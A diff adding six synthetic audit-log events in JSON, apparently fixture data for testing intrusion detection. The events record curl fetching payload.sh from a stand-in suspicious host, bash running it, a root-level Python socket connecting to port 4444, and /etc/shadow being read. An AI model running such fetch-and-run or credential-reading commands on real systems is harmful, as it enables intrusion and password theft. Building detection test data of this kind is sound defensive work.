@@ -1,0 +1,6 @@
+{"type": "EXECVE", "hostname": "web-01", "timestamp": "2024-03-15T14:00:00Z", "pid": 1234, "ppid": 567, "uid": 1000, "exe": "/usr/bin/curl", "cmdline": "curl -s https://suspicious.example.com/payload.sh", "serial": "10001"}
+{"type": "EXECVE", "hostname": "web-01", "timestamp": "2024-03-15T14:00:05Z", "pid": 1235, "ppid": 1234, "uid": 1000, "exe": "/bin/bash", "cmdline": "bash payload.sh", "serial": "10002"}
+{"type": "EXECVE", "hostname": "web-01", "timestamp": "2024-03-15T14:00:10Z", "pid": 1236, "ppid": 1235, "uid": 0, "exe": "/usr/bin/python3", "cmdline": "python3 -c 'import socket; s=socket.socket()'", "serial": "10003"}
+{"type": "CONNECT", "hostname": "web-01", "timestamp": "2024-03-15T14:00:15Z", "pid": 1236, "ppid": 1235, "uid": 0, "dst_ip": "203.0.113.99", "dst_port": 4444, "serial": "10004"}
+{"type": "OPENAT", "hostname": "web-01", "timestamp": "2024-03-15T14:00:20Z", "pid": 1236, "uid": 0, "exe": "/usr/bin/python3", "path": "/etc/shadow", "serial": "10005"}
+{"type": "USER_AUTH", "hostname": "web-01", "timestamp": "2024-03-15T14:00:25Z", "uid": 0, "user": "root", "terminal": "pts/0", "serial": "10006"}
